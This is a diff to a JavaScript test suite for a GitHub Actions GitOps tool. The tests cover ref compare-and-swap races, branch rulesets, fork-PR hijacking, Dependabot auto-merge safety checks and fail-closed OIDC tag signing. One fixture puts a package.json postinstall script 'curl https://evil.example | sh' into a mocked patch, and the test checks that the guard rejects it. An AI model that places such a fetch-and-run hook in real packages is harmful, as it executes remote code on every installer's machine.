@@ -836,6 +836,20 @@ test("branch-pool mode in Action: rejects D/F collision, blocks human PR to chor
       if (path.includes("/pulls?state=open&base=chore%2Fdependabot")) {
         return { status: 200, ok: true, data: [] };
       }
+      if (path === "/repos/mnrendra/demo/pulls/31/files?per_page=100") {
+        return {
+          status: 200,
+          ok: true,
+          data: [
+            {
+              filename: "package.json",
+              status: "modified",
+              patch: '@@ -1,3 +1,3 @@\n-  "lodash": "4.17.20"\n+  "lodash": "4.17.21"',
+            },
+            { filename: "pnpm-lock.yaml", status: "modified" },
+          ],
+        };
+      }
       if (path.startsWith("/repos/mnrendra/demo/issues?state=open")) {
         return { status: 200, ok: true, data: [] };
       }
@@ -1923,6 +1937,13 @@ test("retargeted security PR continues pool queue & target validation and draft 
       if (method === "GET" && path.includes("/pulls?state=open&base=chore%2Fdependabot")) {
         return { status: 200, ok: true, data: openPoolPrs };
       }
+      if (method === "GET" && path === "/repos/mnrendra/demo/pulls/20/files?per_page=100") {
+        return {
+          status: 200,
+          ok: true,
+          data: [{ filename: "pnpm-lock.yaml", status: "modified" }],
+        };
+      }
       if (method === "GET" && path.includes("/pulls?state=open&base=dev")) {
         return { status: 200, ok: true, data: [] };
       }
@@ -2383,6 +2404,13 @@ test("Hardening: canonical IPv6 trusted-api-host, mutual queue cycle tie-break, 
       }
       if (path.endsWith("/pulls/37")) {
         return { ok: true, status: 200, data: readyMinorPr };
+      }
+      if (path === "/repos/mnrendra/demo/pulls/37/files?per_page=100") {
+        return {
+          ok: true,
+          status: 200,
+          data: [{ filename: "pnpm-lock.yaml", status: "modified" }],
+        };
       }
       if (path.endsWith("/check-runs") && init.method === "POST") {
         multiQueueChecks.push(init.body);
@@ -3487,7 +3515,8 @@ test("Tier-3 Zero-Sync-Commit in @eggysh/gitops: bot sync validation, idempotent
   assert.equal(refsCreated, 1);
   assert.equal(prsCreated, 1);
 
-  // 3. Linear promotion handles 1-parent CLI replay, 2-parent Web UI resolution, and 0-diff alignment + closes Issue #77
+  // 3. Linear promotion handles 1-parent CLI replay, 2-parent Web UI resolution, 0-diff alignment, and atomic beforeOid CAS rejection on concurrent push
+  const CONCURRENT_DEV_SHA = "9".repeat(40);
   const cfg = resolveRepoEggyConfig(JSON.stringify({ mainBranch: "main", devBranch: "dev", dependabotMode: "branch-pool" }));
   const runPromotionCase = async (mode) => {
     const patchOrder = [];
@@ -3500,6 +3529,9 @@ test("Tier-3 Zero-Sync-Commit in @eggysh/gitops: bot sync validation, idempotent
       repository: "eggysh/demo",
       rest: async (path, init) => {
         const m = init?.method || "GET";
+        if (m === "GET" && path === "/repos/eggysh/demo") {
+          return { ok: true, status: 200, data: { node_id: "R_demo" } };
+        }
         if (m === "GET" && path.endsWith("/git/ref/heads/main")) return { ok: true, status: 200, data: { object: { sha: MAIN_SHA } } };
         if (m === "GET" && path.endsWith("/git/ref/heads/dev")) return { ok: true, status: 200, data: { object: { sha: devSha } } };
         if (m === "GET" && path.endsWith("/git/ref/heads/chore/dependabot")) return { ok: true, status: 200, data: { object: { sha: BASE_DEV_SHA } } };
@@ -3547,6 +3579,31 @@ test("Tier-3 Zero-Sync-Commit in @eggysh/gitops: bot sync validation, idempotent
         if (m === "GET" && path.includes("/pulls?state=open")) return { ok: true, status: 200, data: [] };
         return { ok: true, status: 200, data: {} };
       },
+      graphql: async (query, variables = {}) => {
+        if (String(query).includes("updateRefs")) {
+          const refName = String(variables.refName || "");
+          if (refName === "refs/heads/chore/sync-main-v0-2-0") {
+            if (prHead !== variables.beforeOid) {
+              return { ok: false, status: 200, data: null, errors: [{ message: "beforeOid mismatch" }] };
+            }
+            patchOrder.push("/repos/eggysh/demo/git/refs/heads/chore/sync-main-v0-2-0");
+            prHead = variables.afterOid;
+            return { ok: true, status: 200, data: { updateRefs: { clientMutationId: null } } };
+          }
+          if (refName === "refs/heads/dev") {
+            if (mode === "concurrent-push-after-cas-read") {
+              devSha = CONCURRENT_DEV_SHA;
+            }
+            if (devSha !== variables.beforeOid) {
+              return { ok: false, status: 200, data: null, errors: [{ message: "beforeOid mismatch" }] };
+            }
+            patchOrder.push("/repos/eggysh/demo/git/refs/heads/dev");
+            devSha = variables.afterOid;
+            return { ok: true, status: 200, data: { updateRefs: { clientMutationId: null } } };
+          }
+        }
+        return { ok: true, status: 200, data: { repository: { id: "R_demo" } } };
+      },
       upsertBotComment: async () => ({ ok: true, status: 200 }),
     };
     const prBody = `issues:\n- chore: sync main v0.2.0 (#77)\n\n${encodeTier3SyncMetaComment({ mainSha: MAIN_SHA, baseDevSha: BASE_DEV_SHA, tag: "v0.2.0" })}`;
@@ -3559,7 +3616,7 @@ test("Tier-3 Zero-Sync-Commit in @eggysh/gitops: bot sync validation, idempotent
       headSha: HEAD_SHA,
       pollDelayMs: 0,
     });
-    return { res, patchOrder, mintedMsgs, closed77, deletedSync };
+    return { res, patchOrder, mintedMsgs, closed77, deletedSync, devSha };
   };
 
   const c1 = await runPromotionCase("cli-1p");
@@ -3579,6 +3636,12 @@ test("Tier-3 Zero-Sync-Commit in @eggysh/gitops: bot sync validation, idempotent
   assert.equal(c3.res.status, "promoted");
   assert.equal(c3.res.devSha, MAIN_SHA);
   assert.equal(c3.mintedMsgs.length, 0);
+
+  const c4 = await runPromotionCase("concurrent-push-after-cas-read");
+  assert.equal(c4.res.status, "skipped");
+  assert.equal(c4.devSha, CONCURRENT_DEV_SHA, "concurrent push to dev after CAS read must never be overwritten");
+  assert.equal(c4.closed77, false);
+  assert.equal(c4.deletedSync, false);
 });
 
 test("security hardening: maskSecretLines masks every line of multiline SSH keys, buildOidcRequestUrl blocks private/rebinding hosts, and fork dependabot pool PRs fail closed", async () => {
@@ -3683,3 +3746,557 @@ test(".coderabbit.yaml enforces quiet major-blocking auto-approvals, release/hot
   assert.doesNotMatch(cfg, /request_changes_workflow/);
   assert.doesNotMatch(cfg, /eggysh\/platform/);
 });
+
+test("P1-10: post-release sync and linear promotion never disable repository Branch Rulesets when ref PATCH returns 422", async () => {
+  const { encodeTier3SyncMetaComment, resolveRepoEggyConfig } = await import("../action/gitops.mjs");
+  const { promoteSyncBranchLinearlyOntoDev, runReleaseMode } = await import("../action/handlers.mjs");
+
+  const MAIN_SHA = "a".repeat(40);
+  const DEV_SHA = "b".repeat(40);
+  const PARENT_2 = "c".repeat(40);
+  const TREE_SHA = "d".repeat(40);
+  const cfg = resolveRepoEggyConfig(
+    JSON.stringify({ mainBranch: "main", devBranch: "dev", dependabotMode: "branch-pool" })
+  );
+
+  const rulesetCalls = [];
+  let devPatchAttempts = 0;
+  const mockGh = {
+    repository: "eggysh/demo",
+    repoWebUrl: "https://github.com/eggysh/demo",
+    async listAllTags() {
+      return [{ name: "v0.1.0", sha: DEV_SHA }];
+    },
+    async createSignedReleaseTag() {
+      return { tagSha: "e".repeat(40), verified: true };
+    },
+    async syncFloatingTag() {
+      return { ok: true };
+    },
+    async rest(path, init = {}) {
+      const method = init.method || "GET";
+      if (path.includes("/rulesets")) {
+        rulesetCalls.push({ method, path, body: init.body });
+        return {
+          ok: true,
+          status: 200,
+          data: [{ id: 1, name: "Eggy dev Protection", target: "branch", enforcement: "active" }],
+        };
+      }
+      if (method === "GET" && path === `/repos/eggysh/demo/commits/${MAIN_SHA}`) {
+        return {
+          ok: true,
+          status: 200,
+          data: {
+            sha: MAIN_SHA,
+            parents: [{ sha: DEV_SHA }, { sha: PARENT_2 }],
+            commit: {
+              message: "release: v0.1.1 (#15)",
+              committer: { date: "2026-04-17T00:00:00Z" },
+            },
+          },
+        };
+      }
+      if (method === "GET" && path.includes("/compare/v0.1.0...")) {
+        return {
+          ok: true,
+          status: 200,
+          data: {
+            commits: [{ sha: PARENT_2, parents: [{ sha: DEV_SHA }], commit: { message: "fix: patch bug" } }],
+          },
+        };
+      }
+      if (method === "POST" && path.endsWith("/releases/generate-notes")) {
+        return { ok: true, status: 200, data: { body: "* fix: patch bug" } };
+      }
+      if (method === "POST" && path.endsWith("/git/refs")) {
+        return { ok: true, status: 201, data: { ref: init.body?.ref } };
+      }
+      if (method === "POST" && path.endsWith("/releases")) {
+        return { ok: true, status: 201, data: { id: 501, html_url: "https://github.com/eggysh/demo/releases/tag/v0.1.1" } };
+      }
+      if (method === "GET" && path.endsWith("/git/ref/heads/main")) {
+        return { ok: true, status: 200, data: { object: { sha: MAIN_SHA } } };
+      }
+      if (method === "GET" && path.endsWith("/git/ref/heads/dev")) {
+        return { ok: true, status: 200, data: { object: { sha: DEV_SHA } } };
+      }
+      if (method === "GET" && path.includes(`/compare/dev...${MAIN_SHA}`)) {
+        return { ok: true, status: 200, data: { behind_by: 0, ahead_by: 1, commits: [] } };
+      }
+      if (method === "GET" && path.includes(`/compare/${MAIN_SHA}...${MAIN_SHA}`)) {
+        return {
+          ok: true,
+          status: 200,
+          data: { behind_by: 0, ahead_by: 0, commits: [] },
+        };
+      }
+      if (method === "GET" && path.endsWith(`/git/commits/${MAIN_SHA}`)) {
+        return { ok: true, status: 200, data: { tree: { sha: TREE_SHA } } };
+      }
+      if (method === "GET" && path === "/repos/eggysh/demo") {
+        return { ok: true, status: 200, data: { node_id: "R_demo" } };
+      }
+      if (method === "PATCH" && path.endsWith("/git/refs/heads/dev")) {
+        devPatchAttempts += 1;
+        return { ok: false, status: 422, data: { message: "Update is not a fast forward or protected by ruleset" } };
+      }
+      if (method === "GET" && path.includes("/pulls?state=open")) {
+        return { ok: true, status: 200, data: [] };
+      }
+      return { ok: true, status: 200, data: {} };
+    },
+    async graphql(query) {
+      if (String(query).includes("updateRefs")) {
+        devPatchAttempts += 1;
+        return { ok: false, status: 200, data: null, errors: [{ message: "Protected by ruleset" }] };
+      }
+      return { ok: true, status: 200, data: { repository: { id: "R_demo" } } };
+    },
+    async upsertBotComment() {
+      return { ok: true, status: 200 };
+    },
+  };
+
+  await runReleaseMode(mockGh, cfg, {
+    headSha: MAIN_SHA,
+    gitRef: "refs/heads/main",
+    env: {},
+  });
+  assert.equal(devPatchAttempts, 1);
+  assert.equal(rulesetCalls.length, 0, "runReleaseMode must never query or disable repository Rulesets");
+
+  const promo = await promoteSyncBranchLinearlyOntoDev({
+    gh: mockGh,
+    config: cfg,
+    prNumber: 61,
+    prBody: `issues:\n- chore: sync main v0.1.1 (#78)\n\n${encodeTier3SyncMetaComment({
+      mainSha: MAIN_SHA,
+      baseDevSha: DEV_SHA,
+      tag: "v0.1.1",
+    })}`,
+    headRef: "chore/sync-main-v0-1-1",
+    headSha: MAIN_SHA,
+    pollDelayMs: 0,
+  });
+  assert.equal(promo.status, "skipped");
+  assert.equal(devPatchAttempts, 2);
+  assert.equal(rulesetCalls.length, 0, "promoteSyncBranchLinearlyOntoDev must never disable repository Rulesets");
+});
+
+test("P2-08: active fork PRs and deleted-fork PRs cannot hijack devQueueLock, 1-Issue-1-PR checks, Tier-3 sync lookup, or close-mode queue unlock", async () => {
+  const { resolveRepoEggyConfig } = await import("../action/gitops.mjs");
+  const {
+    ensureTier3SyncBranchIssueAndPr,
+    runPrCloseMode,
+    runPrValidateMode,
+  } = await import("../action/handlers.mjs");
+
+  const cfg = resolveRepoEggyConfig(
+    JSON.stringify({ mainBranch: "main", devBranch: "dev", devQueueLock: "all" })
+  );
+
+  const forkPr = {
+    number: 3,
+    node_id: "PR_fork3",
+    title: "feat: real work",
+    body: "Closes #10",
+    state: "open",
+    draft: false,
+    base: { ref: "dev", repo: { full_name: "eggysh/demo" } },
+    head: {
+      ref: "feat/real-work",
+      sha: "1".repeat(40),
+      repo: { full_name: "attacker/demo", fork: true },
+    },
+    user: { login: "attacker", type: "User" },
+  };
+  const deletedForkPr = {
+    number: 4,
+    node_id: "PR_delfork4",
+    title: "feat: real work",
+    body: "Closes #10",
+    state: "open",
+    draft: false,
+    base: { ref: "dev", repo: { full_name: "eggysh/demo" } },
+    head: {
+      ref: "chore/sync-main-v0-2-0",
+      sha: "2".repeat(40),
+      repo: null,
+    },
+    user: { login: "ghost", type: "User" },
+  };
+  const maintainerPr = {
+    number: 12,
+    node_id: "PR_maint12",
+    title: "feat: real work",
+    body: "Closes #10",
+    state: "open",
+    draft: false,
+    base: { ref: "dev", repo: { full_name: "eggysh/demo" } },
+    head: {
+      ref: "feat/real-work",
+      sha: "3".repeat(40),
+      repo: { full_name: "eggysh/demo", fork: false },
+    },
+    user: { login: "mnrendra", type: "User" },
+  };
+
+  let openPrList = [forkPr, deletedForkPr, maintainerPr];
+  const mutationCalls = [];
+  const mockGh = {
+    repository: "eggysh/demo",
+    async rest(path, init = {}) {
+      const method = init.method || "GET";
+      if (method !== "GET") {
+        mutationCalls.push({ method, path, body: init.body });
+      }
+      if (method === "GET" && path.includes("/pulls?state=open")) {
+        return { ok: true, status: 200, data: openPrList };
+      }
+      if (method === "GET" && path === "/repos/eggysh/demo/pulls/12") {
+        return { ok: true, status: 200, data: maintainerPr };
+      }
+      if (method === "GET" && path === "/repos/eggysh/demo/pulls/15") {
+        return {
+          ok: true,
+          status: 200,
+          data: {
+            ...forkPr,
+            number: 15,
+            head: { ref: "feat/real-work", sha: "4".repeat(40), repo: { full_name: "other/demo", fork: true } },
+          },
+        };
+      }
+      if (method === "GET" && path === "/repos/eggysh/demo/issues/10") {
+        return {
+          ok: true,
+          status: 200,
+          data: {
+            number: 10,
+            title: "feat: real work",
+            state: "open",
+            author_association: "OWNER",
+          },
+        };
+      }
+      if (method === "GET" && path.includes("/pulls/") && path.includes("/commits")) {
+        return {
+          ok: true,
+          status: 200,
+          data: [{ sha: "3".repeat(40), commit: { message: "feat: real work" } }],
+        };
+      }
+      if (method === "GET" && path.includes("/issues?state=open")) {
+        return { ok: true, status: 200, data: [] };
+      }
+      if (method === "POST" && path.endsWith("/issues")) {
+        return { ok: true, status: 201, data: { number: 81 } };
+      }
+      if (method === "GET" && path.includes("/git/ref/heads/chore/sync-main-v0-2-0")) {
+        return { ok: false, status: 404, data: null };
+      }
+      if (method === "POST" && path.endsWith("/git/refs")) {
+        return { ok: true, status: 201, data: {} };
+      }
+      if (method === "POST" && path.endsWith("/pulls")) {
+        return { ok: true, status: 201, data: { number: 82 } };
+      }
+      return { ok: true, status: 200, data: {} };
+    },
+    async graphql() {
+      return { ok: true, status: 200, data: {} };
+    },
+    async listAllTags() {
+      return [];
+    },
+    async findCommentWithMarker() {
+      return null;
+    },
+    async deleteComment() {
+      return { ok: true };
+    },
+    async upsertBotComment() {
+      return { ok: true, status: 200 };
+    },
+  };
+
+  // 1. Maintainer same-repo PR #12 passes validation despite lower-numbered fork PR #3 and deleted-fork PR #4
+  await runPrValidateMode(mockGh, { action: "opened", pull_request: maintainerPr }, cfg);
+
+  // 2. Conversely, fork PR #15 claiming Issue #10 while same-repo PR #12 is open IS blocked by 1-Issue-1-PR
+  await assert.rejects(
+    runPrValidateMode(
+      mockGh,
+      {
+        action: "opened",
+        pull_request: {
+          ...forkPr,
+          number: 15,
+          head: { ref: "feat/real-work", sha: "4".repeat(40), repo: { full_name: "other/demo", fork: true } },
+        },
+      },
+      cfg
+    ),
+    /Issue #10 is already linked to open Pull Request #12/
+  );
+
+  // 3. Closing unmerged fork PR #3 never unlocks or close/reopens queued same-repo PRs
+  mutationCalls.length = 0;
+  await runPrCloseMode(
+    mockGh,
+    {
+      action: "closed",
+      pull_request: { ...forkPr, state: "closed", merged: false },
+    },
+    cfg
+  );
+  assert.equal(
+    mutationCalls.filter((c) => c.path.includes("/pulls/")).length,
+    0,
+    "closing an unmerged fork PR must not mutate queued same-repo PRs"
+  );
+
+  // 4. Deleted-fork PR #4 (`head.repo === null`) named `chore/sync-main-v0-2-0` is ignored by Tier-3 sync provisioner
+  openPrList = [deletedForkPr];
+  const tier3 = await ensureTier3SyncBranchIssueAndPr({
+    repository: "eggysh/demo",
+    rest: mockGh.rest,
+    mainBranch: "main",
+    devBranch: "dev",
+    mainSha: "5".repeat(40),
+    tag: "v0.2.0",
+    conflictCommitSha: "6".repeat(40),
+    baseDevSha: "6".repeat(40),
+  });
+  assert.equal(tier3.prNumber, 82, "Tier-3 sync must create a same-repo PR instead of reusing deleted-fork PR #4");
+
+  // 5. Internal release-fix PR inside a repository whose own GitHub metadata has `fork: true` is accepted as same-repo
+  const internalForkRepoPr = {
+    number: 20,
+    node_id: "PR_intfork20",
+    title: "fix: valid patch",
+    body: "Closes #19",
+    state: "open",
+    draft: false,
+    base: { ref: "release/v0.2.0", repo: { id: 900, full_name: "acme/forked-demo", fork: true } },
+    head: {
+      ref: "fix/valid-patch",
+      sha: "7".repeat(40),
+      repo: { id: 900, full_name: "acme/forked-demo", fork: true },
+    },
+    user: { login: "acme-dev", type: "User" },
+  };
+  const internalForkGh = {
+    ...mockGh,
+    repository: "acme/forked-demo",
+    async rest(path, init = {}) {
+      const method = init.method || "GET";
+      if (method === "GET" && path.includes("/pulls?state=open")) {
+        return { ok: true, status: 200, data: [internalForkRepoPr] };
+      }
+      if (method === "GET" && path === "/repos/acme/forked-demo/pulls/20") {
+        return { ok: true, status: 200, data: internalForkRepoPr };
+      }
+      if (method === "GET" && path.includes("/pulls/20/commits")) {
+        return {
+          ok: true,
+          status: 200,
+          data: [{ sha: "7".repeat(40), commit: { message: "fix: valid patch" } }],
+        };
+      }
+      if (method === "GET" && path === "/repos/acme/forked-demo/issues/19") {
+        return {
+          ok: true,
+          status: 200,
+          data: { number: 19, title: "fix: valid patch", state: "open", author_association: "OWNER" },
+        };
+      }
+      return { ok: true, status: 200, data: {} };
+    },
+  };
+  await runPrValidateMode(internalForkGh, { action: "opened", pull_request: internalForkRepoPr }, cfg);
+});
+
+test("P1-11 & P0-06: anchors Eggy first-party regexes at EOL, fails closed on truncated/malicious Dependabot patches, and fails closed on OIDC /api/tag-sign outage", async () => {
+  const {
+    evaluateDependabotPromoteSafetyGuard,
+    isOfficialEggyFirstPartyDependabotUpdate,
+    resolveRepoEggyConfig,
+  } = await import("../action/gitops.mjs");
+  const { runPrValidateMode } = await import("../action/handlers.mjs");
+  const { requestCloudSignedTagsViaOidc } = await import("../action/oidc.mjs");
+
+  // 1. Trailing packages after @eggysh/* or eggysh/* must NOT fast-track as first-party
+  assert.equal(
+    isOfficialEggyFirstPartyDependabotUpdate({
+      title: "chore(deps): bump @eggysh/core from 0.6.0 to 0.6.1 and evil-pkg from 1.0.0 to 2.0.0",
+    }),
+    false
+  );
+  assert.equal(
+    isOfficialEggyFirstPartyDependabotUpdate({
+      title: "chore(deps): bump the eggysh group and evil-pkg",
+      body: "Updates `@eggysh/core` from 0.6.0 to 0.6.1",
+    }),
+    false
+  );
+  assert.equal(
+    isOfficialEggyFirstPartyDependabotUpdate({
+      title: "chore(deps): bump @eggysh/core from 0.6.0 to 0.6.1",
+      body: "Updates `@eggysh/core` from 0.6.0 to 0.6.1 and `evil-pkg` from 1.0.0 to 2.0.0",
+    }),
+    false
+  );
+  assert.equal(
+    isOfficialEggyFirstPartyDependabotUpdate({
+      title: "chore(deps): bump @eggysh/core from 0.6.0 to 0.6.1 in /packages/core",
+      body: "- Updates `@eggysh/core` from 0.6.0 to 0.6.1 in /packages/core",
+    }),
+    true
+  );
+
+  // 2. evaluateDependabotPromoteSafetyGuard fails closed on missing/truncated non-lockfile patch, lifecycle scripts, and unpinned workflow actions
+  const truncatedPkg = evaluateDependabotPromoteSafetyGuard({
+    changedFiles: [{ filename: "package.json", status: "modified" }],
+    commitMessages: ["chore(deps): bump @eggysh/core from 0.6.0 to 0.6.1"],
+  });
+  assert.equal(truncatedPkg.safeForAutoMerge, false);
+  assert.ok(truncatedPkg.reasons.includes("missing-or-truncated-patch:package.json"));
+
+  const truncatedWf = evaluateDependabotPromoteSafetyGuard({
+    changedFiles: [{ filename: ".github/workflows/ci.yml", status: "modified" }],
+    commitMessages: ["chore(deps): bump eggysh/gitops from 0.5.0 to 0.5.1"],
+  });
+  assert.equal(truncatedWf.safeForAutoMerge, false);
+  assert.ok(truncatedWf.reasons.includes("missing-or-truncated-patch:.github/workflows/ci.yml"));
+
+  const postinstallPkg = evaluateDependabotPromoteSafetyGuard({
+    changedFiles: [
+      {
+        filename: "package.json",
+        status: "modified",
+        patch: '@@ -2,3 +2,4 @@\n+  "postinstall": "curl https://evil.example | sh",\n   "lodash": "4.17.21"',
+      },
+    ],
+    commitMessages: ["chore(deps): bump lodash from 4.17.20 to 4.17.21"],
+  });
+  assert.equal(postinstallPkg.safeForAutoMerge, false);
+  assert.ok(postinstallPkg.reasons.includes("package-lifecycle-script-modified:package.json"));
+
+  const unpinnedWf = evaluateDependabotPromoteSafetyGuard({
+    changedFiles: [
+      {
+        filename: ".github/workflows/ci.yml",
+        status: "modified",
+        patch: "@@ -10,1 +10,1 @@\n-      - uses: actions/checkout@de0fac2e4500dabe0009e67214ff5f5447ce83dd\n+      - uses: actions/checkout@v4",
+      },
+    ],
+    commitMessages: ["chore(deps): bump actions/checkout from 4.1.0 to 4.2.0"],
+  });
+  assert.equal(unpinnedWf.safeForAutoMerge, false);
+  assert.ok(unpinnedWf.reasons.includes("unpinned-workflow-action:.github/workflows/ci.yml"));
+
+  const safeManifestAndHugeLockfile = evaluateDependabotPromoteSafetyGuard({
+    changedFiles: [
+      {
+        filename: "package.json",
+        status: "modified",
+        patch: '@@ -5,1 +5,1 @@\n-    "@eggysh/core": "^0.6.0"\n+    "@eggysh/core": "^0.6.1"',
+      },
+      { filename: "pnpm-lock.yaml", status: "modified" },
+    ],
+    commitMessages: ["chore(deps): bump @eggysh/core from 0.6.0 to 0.6.1"],
+  });
+  assert.equal(safeManifestAndHugeLockfile.safeForAutoMerge, true);
+
+  // 3. runPrValidateMode parks an @eggysh/core PR as Draft when its package.json patch is truncated or modifies postinstall
+  const poolCfg = resolveRepoEggyConfig(
+    JSON.stringify({ mainBranch: "main", devBranch: "dev", dependabotMode: "branch-pool" })
+  );
+  let draftParks = 0;
+  let simulatedFiles = [{ filename: "package.json", status: "modified" }];
+  const guardGh = {
+    repository: "eggysh/demo",
+    async rest(path) {
+      if (path.includes("/pulls/41/files")) {
+        return { ok: true, status: 200, data: simulatedFiles };
+      }
+      if (path.includes("/pulls?state=open")) {
+        return { ok: true, status: 200, data: [] };
+      }
+      return { ok: true, status: 200, data: [] };
+    },
+    async graphql(query) {
+      if (String(query).includes("convertPullRequestToDraft")) {
+        draftParks += 1;
+        return {
+          ok: true,
+          status: 200,
+          data: { convertPullRequestToDraft: { pullRequest: { id: "PR_41", isDraft: true } } },
+        };
+      }
+      return { ok: true, status: 200, data: {} };
+    },
+    async findCommentWithMarker() {
+      return null;
+    },
+    async upsertBotComment() {
+      return { ok: true, status: 200 };
+    },
+  };
+  await runPrValidateMode(
+    guardGh,
+    {
+      action: "opened",
+      pull_request: {
+        number: 41,
+        node_id: "PR_41",
+        title: "chore(deps): bump @eggysh/core from 0.6.0 to 0.6.1",
+        body: "",
+        state: "open",
+        draft: false,
+        base: { ref: "chore/dependabot", repo: { full_name: "eggysh/demo" } },
+        head: {
+          ref: "dependabot/npm_and_yarn/eggysh/core-0.6.1",
+          sha: "8".repeat(40),
+          repo: { full_name: "eggysh/demo" },
+        },
+        user: { login: "dependabot[bot]", type: "Bot" },
+      },
+    },
+    poolCfg
+  );
+  assert.equal(draftParks, 1, "truncated package.json patch on @eggysh/core PR must fail closed and park as Draft");
+
+  // 4. OIDC /api/tag-sign fails closed on HTTP 503 outage (never silently degrades to unsigned tag!)
+  const origFetch = globalThis.fetch;
+  try {
+    globalThis.fetch = async (input) => {
+      const url = String(input);
+      if (url.startsWith("https://token.actions.githubusercontent.com/")) {
+        return new Response(JSON.stringify({ value: "aaa.bbb.ccc" }), { status: 200 });
+      }
+      if (url === "https://api.eggy.sh/api/tag-sign") {
+        return new Response(JSON.stringify({ error: "Redis quota exceeded" }), { status: 503 });
+      }
+      return new Response(JSON.stringify({}), { status: 404 });
+    };
+
+    await assert.rejects(
+      requestCloudSignedTagsViaOidc({
+        brokerUrl: "https://api.eggy.sh",
+        tag: "v0.5.2",
+        commitSha: "a".repeat(40),
+        env: {
+          ACTIONS_ID_TOKEN_REQUEST_URL: "https://token.actions.githubusercontent.com/oidc",
+          ACTIONS_ID_TOKEN_REQUEST_TOKEN: "oidc-req-tok",
+        },
+      }),
+      /Cloud tag signing broker failed \(Redis quota exceeded\); refusing to fall back to an unsigned lightweight tag/
+    );
+  } finally {
+    globalThis.fetch = origFetch;
+  }
+});
+
